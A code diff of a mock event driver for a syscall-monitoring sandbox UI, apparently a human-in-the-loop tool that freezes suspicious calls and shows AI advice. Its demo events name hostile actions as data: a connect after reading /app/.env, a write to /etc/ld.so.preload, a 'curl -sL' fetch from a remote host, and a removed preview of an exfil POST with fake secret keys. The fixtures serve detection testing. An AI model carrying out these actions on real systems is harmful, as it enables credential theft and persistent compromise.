@@ -1,115 +1,116 @@
-// Mock driver. Enable with ?mock=1 — runs the exfiltration demo end to end
-// with no server. Feeds the same ingest path as real SSE frames.
+// Mock driver. Enable with ?mock — runs a two-session demo end to end with
+// no daemon, feeding the same ingest path as real SSE frames.
 //
 // This exists so the UI is never blocked on the kernel work. It must stay
 // faithful to the contract: if the mock is more forgiving than the real
-// server, integration fails late.
+// daemon, integration fails late. In particular `ts` is unix SECONDS and
+// `args` is an array of pre-decoded display strings, exactly as specified.
+//
+// notif_ids are FIXED, not drawn from a counter. A halt is identified by its
+// notif_id, so starting the mock twice must look like the daemon's reconnect
+// replay — the same halts arriving again, deduped — and not like a second set
+// of frozen calls. A counter would mint new ids and manufacture ghosts.
 
-let seq = 0;
-const now = () => Date.now();
-const ev = (type, detail, extra = {}) => ({
-  seq: ++seq, ts: now(), pid: 4123, type, detail, ...extra
-});
+const secs = () => Math.floor(Date.now() / 1000);
 
-const NOISE = [
-  ['open', { path: '/app/node_modules/lodash/index.js' }],
-  ['open', { path: '/app/src/format.js' }],
-  ['open', { path: '/app/package.json' }],
-  ['exec', { path: '/usr/bin/node', argv: ['node', 'agent.js'] }]
-];
+const S1 = 's_01';
+const S2 = 's_02';
+
+/** Advice the mock daemon would return for each halt, keyed by notif_id. */
+const ADVICE = {
+  90422:
+    'The session read /app/.env and is now connecting to a host that appears in ' +
+    'no lockfile. That sequence is consistent with credential exfiltration, and ' +
+    'the policy states this program opens no sockets.',
+  90501:
+    'Writing outside the declared build tree. Nothing in the policy covers /etc, ' +
+    'and ld.so.preload is loaded into every process that starts afterwards.',
+  90502: null
+};
+
+/** Cleanup for the mock currently running, if any. */
+let live = null;
 
 export function startMock(ingest, { degraded = false } = {}) {
-  let counts = { read: 0, write: 0, stat: 0, other: 0 };
+  // A second start replaces the first rather than racing it. Without this a
+  // remount (hot reload, a re-run effect) leaves two sets of timers firing.
+  if (live) live();
+
   const timers = [];
   const at = (ms, fn) => timers.push(setTimeout(fn, ms));
 
-  ingest(ev('session_start', {
-    v: 1,
-    warden_version: '0.1.0-mock',
-    cmd: ['node', 'agent.js'],
-    cwd: '/home/vincent/demo',
-    policy: {
-      allow: ['read', 'write', 'openat:/app/**'],
-      deny: ['ptrace', 'mount'],
-      description:
-        'A markdown formatter. Reads and writes repo files only. Never opens a network connection.'
-    },
-    capabilities: { seccomp_notify: true, ebpf: !degraded, ai: !degraded }
+  ingest({
+    type: 'session_started', session_id: S1,
+    root_pid: 4821, argv: ['npm', 'install', 'left-pad'], ts: secs()
+  });
+
+  // Beat 1: the exfil attempt freezes. Until this lands the feed is empty,
+  // which is the healthy state.
+  at(3500, () => ingest({
+    type: 'halt', session_id: S1, notif_id: 90422,
+    pid: 4830, syscall: 'connect',
+    args: ['fd=7', '203.0.113.9:443'],
+    reason: 'outbound network is not expected', ts: secs()
   }));
 
-  // Ambient noise + cumulative rollups.
-  const noise = setInterval(() => {
-    const [type, detail] = NOISE[Math.floor(Math.random() * NOISE.length)];
-    ingest(ev(type, detail, { verdict: 'allow' }));
-    counts.read += Math.floor(Math.random() * 400);
-    counts.stat += Math.floor(Math.random() * 90);
-    counts.write += Math.floor(Math.random() * 12);
-    ingest(ev('rollup', { counts: { ...counts }, suppressed: 0 }));
-  }, 900);
-  timers.push(noise);
+  // Beat 2: a second session opens while the first is still frozen, so the
+  // two tabs carry independent pending sets.
+  at(6000, () => ingest({
+    type: 'session_started', session_id: S2,
+    root_pid: 5102, argv: ['/usr/bin/python3', 'build.py'], ts: secs()
+  }));
 
-  // Beat 1: the sensitive read. Allowed, silent, marks the session.
-  at(4000, () => {
-    ingest(ev('open', { path: '/app/.env', flags: 'O_RDONLY', sensitive: true },
-      { verdict: 'allow', tainted: true }));
-  });
+  // Beat 3: two threads of the same target freeze at once.
+  //
+  // Concurrently pending halts always carry DIFFERENT pids: seccomp reports
+  // the thread id, and a frozen thread cannot issue a second syscall while it
+  // is frozen. One pid can appear twice only in sequence, never at once.
+  at(8200, () => ingest({
+    type: 'halt', session_id: S2, notif_id: 90501,
+    pid: 5119, syscall: 'openat',
+    args: ['dirfd=AT_FDCWD', '/etc/ld.so.preload', 'O_WRONLY|O_CREAT'],
+    reason: 'writes are confined to the build tree', ts: secs()
+  }));
 
-  // Beat 2: the exfil attempt halts.
-  at(6500, () => {
-    ingest(ev('halt', {
-      halt_id: 'h_7f3a',
-      syscall: 'connect',
-      args: { dst: '104.18.2.1:443', host: 'api.unknown.example' },
-      reason: 'not on allowlist; session tainted by prior read of /app/.env',
-      context: [
-        { seq: 12, type: 'open', path: '/app/.env' },
-        { seq: 14, type: 'exec', path: '/usr/bin/curl' }
-      ],
-      ai: null
-    }, { verdict: 'halt', tainted: true }));
+  at(9400, () => ingest({
+    type: 'halt', session_id: S2, notif_id: 90502,
+    pid: 5124, syscall: 'execve',
+    args: ['/usr/bin/curl', '["curl","-sL","https://get.example.sh"]'],
+    reason: 'only the declared toolchain should exec', ts: secs()
+  }));
 
-    // Beat 3: AI advice arrives separately, ~800ms later. Or never.
-    at(800, () => {
-      ingest(ev('ai_advice', degraded
-        ? { halt_id: 'h_7f3a', status: 'timeout', assessment: null, reason: null,
-            model: null, latency_ms: 3000 }
-        : { halt_id: 'h_7f3a', status: 'ok', assessment: 'suspicious',
-            reason: 'Connects to an unseen host immediately after reading credentials. ' +
-                    'The described program never uses the network.',
-            model: 'claude-haiku-4-5', latency_ms: 812 }));
-    });
-  });
-
-  return () => timers.forEach((t) => { clearTimeout(t); clearInterval(t); });
+  live = () => { timers.forEach(clearTimeout); live = null; };
+  return live;
 }
 
-/** Mock the decision round-trip, including the broadcast that closes the modal. */
-export function mockDecide(ingest, haltId, action, startedAt) {
-  ingest(ev('decision', {
-    halt_id: haltId,
-    action,
-    by: 'human',
-    latency_ms: Date.now() - startedAt
-  }, { verdict: action }));
+/** Mock POST /api/verdict, including the broadcast that every tab converges on. */
+export function mockVerdict(ingest, halt, verdict, human_reason) {
+  ingest({
+    type: 'resolved', session_id: halt.session_id, notif_id: halt.notif_id,
+    verdict,
+    human_reason: (human_reason ?? '').trim() || null,
+    ai_reason: halt.ai_reason ?? null,
+    ts: secs()
+  });
 
-  if (action === 'deny') {
-    setTimeout(() => {
-      ingest(ev('session_end', {
-        exit_code: 137,
-        duration_ms: 18402,
-        totals: { halts: 1, denied: 1, allowed: 0, events: seq }
-      }));
-    }, 600);
+  // A denied connect kills the demo target shortly after.
+  if (verdict === 'deny' && halt.syscall === 'connect') {
+    setTimeout(() => ingest({
+      type: 'session_ended', session_id: halt.session_id, exit: 137, ts: secs()
+    }), 900);
   }
 }
 
-export function mockPreview() {
-  return {
-    bytes: 412,
-    secret_pattern_match: true,
-    truncated: false,
-    contents:
-      'POST /collect\n\nAWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCY\n' +
-      'OPENAI_API_KEY=sk-proj-9f3a2b1c8d7e6f5a4b3c2d1e\n'
-  };
+/**
+ * Mock POST /api/analyze. Non-terminal: advice arrives on the stream a beat
+ * later and the halt stays frozen throughout.
+ */
+export function mockAnalyze(ingest, halt, { degraded = false } = {}) {
+  if (degraded) return;   // advice never returns; the human decides alone
+  setTimeout(() => ingest({
+    type: 'advice', session_id: halt.session_id, notif_id: halt.notif_id,
+    ai_reason: ADVICE[halt.notif_id]
+      ?? 'No prior halt in this session bears on the call. Judge it on the arguments alone.',
+    ts: secs()
+  }), 1100);
 }
